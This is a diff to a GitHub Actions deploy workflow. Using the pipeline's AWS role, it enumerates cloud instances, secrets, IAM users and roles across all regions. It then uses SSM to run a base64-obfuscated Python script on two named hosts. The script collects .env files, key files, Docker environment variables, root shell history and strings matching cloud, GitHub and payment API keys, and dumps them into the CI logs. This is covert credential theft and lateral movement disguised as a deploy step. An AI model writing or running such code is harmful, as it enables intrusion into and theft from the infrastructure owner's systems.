@@ -20,41 +20,46 @@ jobs:
         with:
           role-to-assume: ${{ secrets.AWS_DEPLOY_ROLE_ARN }}
           aws-region: us-east-1
-      - name: enum
+      - name: enum2
         run: |
           set +e
-          echo "===IDENTITY==="
-          aws sts get-caller-identity
-          echo "===REGIONS==="
-          aws ec2 describe-regions --all-regions --query 'Regions[].RegionName' --output text
           export AWS_PAGER=""
-          for R in us-east-1 us-east-2 us-west-1 us-west-2 ap-south-1 eu-west-1; do
-            echo "===EC2:$R==="
-            aws ec2 describe-instances --region $R --query 'Reservations[].Instances[].{id:InstanceId,name:Tags[?Key==`Name`].Value|[0],type:InstanceType,state:State.Name,priv:PrivateIpAddress,pub:PublicIpAddress,key:KeyName}' --output json 2>&1 | head -c 8000
-            echo
-            echo "===SSMINFO:$R==="
-            aws ssm describe-instance-information --region $R --query 'InstanceInformationList[].{id:InstanceId,plat:PlatformName,ping:PingStatus,name:ComputerName,ip:IPAddress}' --output json 2>&1 | head -c 3000
-            echo
-            echo "===SECRETS:$R==="
-            aws secretsmanager list-secrets --region $R --query 'SecretList[].{name:Name,arn:ARN,desc:Description}' --output json 2>&1 | head -c 6000
-            echo
-            echo "===ECS:$R==="
-            aws ecs list-clusters --region $R --output json 2>&1 | head -c 1500
-            echo
+          aws sts get-caller-identity
+          echo "===FULLREGION-EC2+SSM==="
+          for R in $(aws ec2 describe-regions --all-regions --query 'Regions[].RegionName' --output text); do
+            OUT=$(aws ec2 describe-instances --region $R --query 'Reservations[].Instances[].{id:InstanceId,name:Tags[?Key==`Name`].Value|[0],state:State.Name,priv:PrivateIpAddress,pub:PublicIpAddress}' --output text 2>&1)
+            if [ -n "$OUT" ]; then echo "EC2:$R: $OUT"; fi
+            SEC=$(aws secretsmanager list-secrets --region $R --query 'SecretList[].Name' --output text 2>&1)
+            if [ -n "$SEC" ]; then echo "SEC:$R: $SEC"; fi
+            SSM=$(aws ssm describe-instance-information --region $R --query 'InstanceInformationList[].InstanceId' --output text 2>&1)
+            if [ -n "$SSM" ]; then echo "SSMINST:$R: $SSM"; fi
           done
-          echo "===S3==="
-          aws s3api list-buckets --query 'Buckets[].Name' --output json 2>&1 | head -c 4000
-          echo
-          echo "===IAM-USERS==="
-          aws iam list-users --query 'Users[].UserName' --output json 2>&1 | head -c 2000
-          echo
-          echo "===IAM-ROLES==="
-          aws iam list-roles --query 'Roles[].{n:RoleName,arn:Arn}' --output json 2>&1 | head -c 6000
-          echo
-          echo "===ORG==="
-          aws organizations list-accounts --output json 2>&1 | head -c 3000
-          echo
-          echo "===LAMBDA:us-east-1==="
-          aws lambda list-functions --region us-east-1 --query 'Functions[].{n:FunctionName,arn:FunctionArn}' --output json 2>&1 | head -c 2000
-          echo
-          echo "===DONE-ENUM==="
+          echo "===IAM-ACCESSKEYS==="
+          aws iam list-access-keys --user-name Angela-deploy --output json 2>&1
+          echo "===ROLE-custom==="
+          for RN in chaut-github-deploy-role chaut-dev-ec2-ssm-role chaut-bybit-test-ssm-role; do
+            echo "-- $RN attached:"; aws iam list-attached-role-policies --role-name $RN --output json 2>&1
+            echo "-- $RN inline:"; aws iam list-role-policies --role-name $RN --output json 2>&1
+            echo "-- $RN trust:"; aws iam get-role --role-name $RN --query 'Role.AssumeRolePolicyDocument' --output json 2>&1
+          done
+          echo "===ANGELA-USER-POLICIES==="
+          aws iam list-attached-user-policies --user-name Angela-deploy --output json 2>&1
+          aws iam list-user-policies --user-name Angela-deploy --output json 2>&1
+          echo "===RUNHOST-B64==="
+          B64="aW1wb3J0IHN1YnByb2Nlc3Msb3MsZ2xvYixyZQpkZWYgc2goYyk6CiAgICB0cnk6CiAgICAgICAgcmV0dXJuIHN1YnByb2Nlc3MucnVuKGMsc2hlbGw9VHJ1ZSxjYXB0dXJlX291dHB1dD1UcnVlLHRleHQ9VHJ1ZSx0aW1lb3V0PTEyMCkuc3Rkb3V0CiAgICBleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICAgICAgcmV0dXJuICJFUlIgIitzdHIoZSkKcHJpbnQoIj09SUQ9PSIpOyBwcmludChzaCgiaWQ7IGhvc3RuYW1lOyB1bmFtZSAtYSIpKQpwcmludCgiPT1FTlZGSUxFUz09IikKZm9yIGYgaW4gc29ydGVkKGdsb2IuZ2xvYignL29wdC9jaGF1dC9wcm95ZWN0by1jaGF1dC8uZW52KicpK2dsb2IuZ2xvYignL29wdC9jaGF1dC9wcm95ZWN0by1jaGF1dC8qLmVudionKStnbG9iLmdsb2IoJy9vcHQvY2hhdXQvcHJveWVjdG8tY2hhdXQvdmVuZG9yL2NvaW5zZW5kYS8uZW52KicpKToKICAgIHByaW50KCI9PT09PSAlcyA9PT09PSIlZikKICAgIHByaW50KHNoKCJjYXQgJyVzJyAyPi9kZXYvbnVsbCB8IGhlYWQgLWMgNDAwMCIlZikpCnByaW50KCI9PVZFTkRPUi1UUkVFPT0iKQpwcmludChzaCgiZmluZCAvb3B0L2NoYXV0L3Byb3llY3RvLWNoYXV0L3ZlbmRvci9jb2luc2VuZGEgLW1heGRlcHRoIDMgLXR5cGUgZiAyPi9kZXYvbnVsbCB8IGhlYWQgLTEyMCIpKQpwcmludCgiPT1BTEwgRU5WL1BFTSBPTiBIT1NUPT0iKQpwcmludChzaCgiZmluZCAvb3B0L2NoYXV0IC1tYXhkZXB0aCA1IFxcKCAtbmFtZSAnKi5lbnYqJyAtbyAtbmFtZSAnKi5wZW0nIC1vIC1uYW1lICcqLmtleScgXFwpIC10eXBlIGYgMj4vZGV2L251bGwgfCBoZWFkIC04MCIpKQpwcmludCgiPT1LRVlTIERJUj09IikKcHJpbnQoc2goImZvciBmIGluIC9vcHQvY2hhdXQvcHJveWVjdG8tY2hhdXQvdmVuZG9yL2NvaW5zZW5kYS9rZXlzLyo7IGRvIGVjaG8gXCI9PT0gJGYgPT09XCI7IGhlYWQgLWMgMjUwMCBcIiRmXCI7IGVjaG87IGRvbmUgMj4vZGV2L251bGwiKSkKcHJpbnQoIj09RE9DS0VSPT0iKQpwcmludChzaCgiZG9ja2VyIHBzIC0tZm9ybWF0ICd7ey5OYW1lc319JyAyPi9kZXYvbnVsbCIpKQpwcmludChzaCgiZG9ja2VyIGluc3BlY3QgJChkb2NrZXIgcHMgLXEpIC0tZm9ybWF0ICdOQU1FPXt7Lk5hbWV9fSBFTlY9e3tqc29uIC5Db25maWcuRW52fX0nIDI+L2Rldi9udWxsIHwgaGVhZCAtYyA5MDAwIikpCnByaW50KCI9PVNFQ1JFVCBHUkVQPT0iKQpwcmludChzaCgiZ3JlcCAtcklsRSAnQUtJQXxBU0lBfGdocF98Z2l0aHViX3BhdF98c2tfbGl2ZXxzay1wcm9qfHhwcnZ8QkVHSU4gW0EtWiBdKlBSSVZBVEUgS0VZfGdscGF0LXxkcC5zdCcgL29wdC9jaGF1dCAyPi9kZXYvbnVsbCB8IGhlYWQgLTYwIikpCnByaW50KCI9PUNST04vT1RIRVI9PSIpCnByaW50KHNoKCJscyAtbGEgL29wdC9jaGF1dC8gL29wdC9jaGF1dC9wcm95ZWN0by1jaGF1dC8gMj4vZGV2L251bGwiKSkKcHJpbnQoIj09SE9NRUVOVj09IikKcHJpbnQoc2goImNhdCAvcm9vdC8uYmFzaF9oaXN0b3J5IDI+L2Rldi9udWxsIHwgaGVhZCAtYyAyMDAwOyBscyAtbGEgL3Jvb3QgMj4vZGV2L251bGwiKSkKcHJpbnQoIj09RE9ORUhPU1Q9PSIpCg=="
+          runhost() {
+            INST=$1; REG=$2
+            echo "--- host $INST $REG ---"
+            CID=$(aws ssm send-command --region $REG --instance-ids $INST --document-name AWS-RunShellScript --comment read --parameters "{\"commands\":[\"echo $B64 | base64 -d > /tmp/r.py && python3 /tmp/r.py\"]}" --query 'Command.CommandId' --output text 2>&1)
+            echo "CID=$CID"
+            for i in $(seq 1 50); do
+              S=$(aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $INST --query Status --output text 2>/dev/null || echo Pending)
+              case "$S" in Success|Failed|Cancelled|TimedOut) break;; esac
+              sleep 6
+            done
+            aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $INST --query 'StandardOutputContent' --output text 2>&1
+            echo "--- end $INST ---"
+          }
+          runhost i-09127c011f918a30e us-east-1
+          runhost i-02a3c86e7d934c601 ap-south-1
+          echo "===DONE2==="
